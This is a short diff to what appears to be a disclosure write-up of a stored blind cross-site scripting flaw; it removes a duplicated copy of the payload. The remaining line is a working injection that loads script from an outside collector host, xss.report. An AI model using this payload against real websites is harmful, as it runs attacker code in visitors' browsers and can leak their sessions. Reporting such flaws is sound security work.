@@ -23,7 +23,7 @@ A Stored Blind Cross-Site Scripting (XSS) vulnerability was identified in Deskfl
 
 **Payload:**
 ```html
-'"><script src=https://xss.report/c/hakama6969></script>'"><script src=https://xss.report/c/hakama6969></script>
+'"><script src=https://xss.report/c/hakama6969></script>
 ```
 
 **Observed Result:**
